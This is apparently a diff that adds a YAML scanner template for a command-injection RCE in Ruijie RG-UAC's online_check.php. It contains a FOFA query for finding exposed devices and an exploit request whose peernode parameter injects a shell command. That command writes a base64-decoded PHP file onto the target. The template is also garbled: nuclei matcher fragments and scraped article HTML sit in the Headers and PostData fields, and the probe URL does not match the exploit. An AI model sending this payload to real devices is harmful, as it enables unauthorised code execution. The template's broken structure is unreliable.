@@ -1,0 +1,143 @@
+Id:
+VulnIde: 'vuln-Tss-19910'
+Name: '锐捷Ruijie-UAC online_check.php存在RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/view/vpn/autovpn/ttt.php'
+    Headers: |-
+      matchers-condition: and
+      matchers: 
+    PostData: |-
+      - type: word
+      part: body_2
+      words:
+      - 'PHP Version'
+      - type: status
+      status:
+      - 200
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745846021988609.png" alt="image"%3E%3C/p%3E
+      #  锐捷Ruijie-UAC online_check.php存在RCE
+      joyboy  fly的渗透学习笔记   2024-03-09 17:34
+      **一、免责声明：**
+      ****
+      本次文章仅限个人学习使用，如有非法用途均与作者无关，且行且珍惜；由于传播、利用本公众号所提供的信息而造成的任何直接或者间接的后果及损失，均由使用者本人负责，公众号及作者不为此承担任何责任，一旦造成后果请自行承担！如有侵权烦请告知，我们会立即删除整改并向您致以歉意。谢谢！
+      **二、产品介绍：**
+      ****
+      ![image](https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745846020447722.png)
+      **三、资产梳理：**
+      ****
+      fofa：title="RG-UAC登录页面"
+      **四、漏洞复现：**
+      ****
+      ![image](https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745846020608826.png)
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】锐捷Ruijie-UAC online_check.php存在RCE
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E锐捷Ruijie-UAC online_check.php存在RCE%3C/h1%3E
+  %3Cp%3Ejoyboy fly的渗透学习笔记 2024-03-09 17:34%3C/p%3E
+  %3Cp%3E%3Cstrong%3E一、免责声明：%3C/strong%3E%3C/p%3E
+  %3Chr%3E
+  %3Cp%3E      本次文章仅限个人学习使用，如有非法用途均与作者无关，且行且珍惜；由于传播、利用本公众号所提供的信息而造成的任何直接或者间接的后果及损失，均由使用者本人负责，公众号及作者不为此承担任何责任，一旦造成后果请自行承担！如有侵权烦请告知，我们会立即删除整改并向您致以歉意。谢谢！%3C/p%3E
+  %3Cp%3E%3Cstrong%3E二、产品介绍：%3C/strong%3E%3C/p%3E
+  %3Chr%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745846020447722.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E三、资产梳理：%3C/strong%3E%3C/p%3E
+  %3Chr%3E
+  %3Cp%3Efofa：title="RG-UAC登录页面"%3C/p%3E
+  %3Cp%3E%3Cstrong%3E四、漏洞复现：%3C/strong%3E%3C/p%3E
+  %3Chr%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745846020608826.png" alt="image"%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /view/vpn/autovpn/online_check.php?peernode=%20|%20`echo%20PD9waHAgcGhwaW5mbygpOw==%20|%20base64%20-d%20%3E%20t1.php` HTTP/1.1
+  Host: target
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:122.0) Gecko/20100101 Firefox/122.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, def
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-52127）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=152127
+  https://github.com/gelusus/wxvl
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745846020447722.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745846020608826.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745846021988609.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 锐捷Ruijie-UAC online_check.php存在RCE
+    Description: |
+      【语料描述】锐捷Ruijie-UAC online_check.php存在RCE
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E锐捷Ruijie-UAC online_check.php存在RCE%3C/h1%3E
+      %3Cp%3Ejoyboy fly的渗透学习笔记 2024-03-09 17:34%3C/p%3E
+      %3Cp%3E%3Cstrong%3E一、免责声明：%3C/strong%3E%3C/p%3E
+      %3Chr%3E
+      %3Cp%3E      本次文章仅限个人学习使用，如有非法用途均与作者无关，且行且珍惜；由于传播、利用本公众号所提供的信息而造成的任何直接或者间接的后果及损失，均由使用者本人负责，公众号及作者不为此承担任何责任，一旦造成后果请自行承担！如有侵权烦请告知，我们会立即删除整改并向您致以歉意。谢谢！%3C/p%3E
+      %3Cp%3E%3Cstrong%3E二、产品介绍：%3C/strong%3E%3C/p%3E
+      %3Chr%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745846020447722.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E三、资产梳理：%3C/strong%3E%3C/p%3E
+      %3Chr%3E
+      %3Cp%3Efofa：title="RG-UAC登录页面"%3C/p%3E
+      %3Cp%3E%3Cstrong%3E四、漏洞复现：%3C/strong%3E%3C/p%3E
+      %3Chr%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745846020608826.png" alt="image"%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /view/vpn/autovpn/online_check.php?peernode=%20|%20`echo%20PD9waHAgcGhwaW5mbygpOw==%20|%20base64%20-d%20%3E%20t1.php` HTTP/1.1
+      Host: target
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:122.0) Gecko/20100101 Firefox/122.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, def
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-52127）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-52127)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-52127). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
